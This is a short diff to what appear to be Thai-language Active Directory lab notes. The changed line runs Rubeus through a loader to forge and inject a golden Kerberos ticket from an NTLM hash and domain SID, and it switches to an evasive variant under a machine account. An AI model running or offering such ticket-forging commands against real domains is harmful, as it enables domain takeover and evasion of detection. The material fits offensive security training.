@@ -27,7 +27,7 @@ Rubeus.exe golden /user:Administrator /domain:corp.local /sid:S-1-5-21-xxxxxxxxx
 
 อันนี้ดีกว่า
 ```powershell
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args golden /ntlm:b205f1ca05bedace801893d6aa5aca27 /sid:S-1-5-21-719815819-3726368948-3917688648 /user:Administrator /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-golden /ntlm:b205f1ca05bedace801893d6aa5aca27 /sid:S-1-5-21-719815819-3726368948-3917688648 /user:DCORP-MSSQL$ /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
 ```
 
 **นำตั๋วไปใช้**
